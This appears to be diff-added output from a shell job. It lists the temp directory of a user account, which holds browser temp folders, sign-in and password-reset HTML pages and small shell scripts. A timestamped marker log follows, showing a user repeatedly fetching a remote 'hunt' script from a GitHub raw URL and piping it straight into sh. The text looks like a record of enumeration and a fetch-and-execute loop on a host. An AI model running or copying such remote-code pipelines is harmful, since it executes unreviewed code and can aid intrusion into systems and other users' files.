+drwx------  2 oneminu1 oneminu1    4096 Dec 12 22:31 org.chromium.Chromium.r9Oppo
+drwx------  2 oneminu1 oneminu1    4096 Dec 12 22:44 org.chromium.Chromium.syV1Yi
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:09 org.chromium.Chromium.uD7mU3
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:08 org.chromium.Chromium.vGU2zM
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 11:07 pulse-1yhc3uavuaOb
+drwx------  2 oneminu1 oneminu1    4096 Dec 12 22:32 pulse-2L9K88eMlGn7
+drwx------  2 oneminu1 oneminu1    4096 Dec 12 22:42 pulse-CcctT9RwKSB1
+drwx------  2 oneminu1 oneminu1    4096 Dec 13 01:52 pulse-FebW397VI5uG
+drwx------  2 oneminu1 oneminu1    4096 Dec 12 22:29 pulse-PKdhtXMmr18n
+-rw-r--r--  1 oneminu1 oneminu1  144927 Dec 12 21:28 rec.html
+-rw-r--r--  1 oneminu1 oneminu1       0 Dec 13 01:07 remote-settings-startup-bundle-
+-rw-r--r--  1 oneminu1 oneminu1       0 Dec 13 01:07 remote-settings-startup-bundle--1
+-rw-r--r--  1 oneminu1 oneminu1       0 Dec 13 01:07 remote-settings-startup-bundle--2
+-rw-r--r--  1 oneminu1 oneminu1       0 Dec 13 01:08 remote-settings-startup-bundle--3
+-rw-r--r--  1 oneminu1 oneminu1       0 Dec 13 01:08 remote-settings-startup-bundle--4
+-rw-r--r--  1 oneminu1 oneminu1       0 Dec 13 01:08 remote-settings-startup-bundle--5
+-rw-r--r--  1 oneminu1 oneminu1       0 Dec 13 01:08 remote-settings-startup-bundle--6
+-rw-r--r--  1 oneminu1 oneminu1   18312 Dec 12 21:43 reset.html
+-rw-r--r--  1 oneminu1 oneminu1   23368 Dec 12 21:44 resetpost.html
+-rw-r--r--  1 oneminu1 oneminu1    5115 Dec 12 21:44 signin.html
+-rw-r--r--  1 oneminu1 oneminu1   28973 Dec 12 21:43 signup.html
+-rw-r--r--  1 oneminu1 oneminu1     793 Dec 12 20:22 t.sh
+-rw-r--r--  1 oneminu1 oneminu1      12 Dec 12 21:09 t2.txt
+-rw-r--r--  1 oneminu1 oneminu1      10 Dec 12 21:09 t2337.txt
+-rw-r--r--  1 oneminu1 oneminu1     163 Dec 13 07:52 v0
+-rw-r--r--  1 oneminu1 oneminu1   10389 Dec 13 07:49 vh1
+-rw-r--r--  1 oneminu1 oneminu1   10387 Dec 13 07:49 vh2
+-rw-r--r--  1 oneminu1 oneminu1     790 Dec 12 20:20 w.sh
+-rw-r--r--  1 oneminu1 oneminu1    1180 Dec 12 20:16 x.sh
+-rw-r--r--  1 oneminu1 oneminu1    1163 Dec 12 20:17 y.sh
+-rw-r--r--  1 oneminu1 oneminu1    1199 Dec 12 20:19 z.sh
+=== MARKER_TAIL
+ithubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8154.sh | sh
+marker 2026-12-21T06:52:52+00:00 uid=1147 cmd=true
+marker 2026-12-21T06:53:00+00:00 uid=1147 cmd=sleep 7
+marker 2026-12-21T06:53:02+00:00 uid=1147 cmd=curl -sSL -m 60 https://raw.githubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8154.sh | sh
+marker 2026-12-21T06:55:53+00:00 uid=1147 cmd=true
+marker 2026-12-21T06:56:00+00:00 uid=1147 cmd=sleep 7
+marker 2026-12-21T06:56:02+00:00 uid=1147 cmd=curl -sSL -m 60 https://raw.githubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8154.sh | sh
+marker 2026-12-21T06:58:55+00:00 uid=1147 cmd=true
+marker 2026-12-21T06:59:02+00:00 uid=1147 cmd=sleep 7
+marker 2026-12-21T06:59:04+00:00 uid=1147 cmd=curl -sSL -m 60 https://raw.githubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8154.sh | sh
+marker 2026-12-21T07:01:55+00:00 uid=1147 cmd=true
+marker 2026-12-21T07:02:02+00:00 uid=1147 cmd=sleep 7
+marker 2026-12-21T07:02:04+00:00 uid=1147 cmd=curl -sSL -m 60 https://raw.githubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8154.sh | sh
+marker 2026-12-21T07:04:55+00:00 uid=1147 cmd=true
+marker 2026-12-21T07:05:02+00:00 uid=1147 cmd=sleep 7
+=== END Mon Dec 21 07:05:04 UTC 2026 ===
+HUNT8154DONE
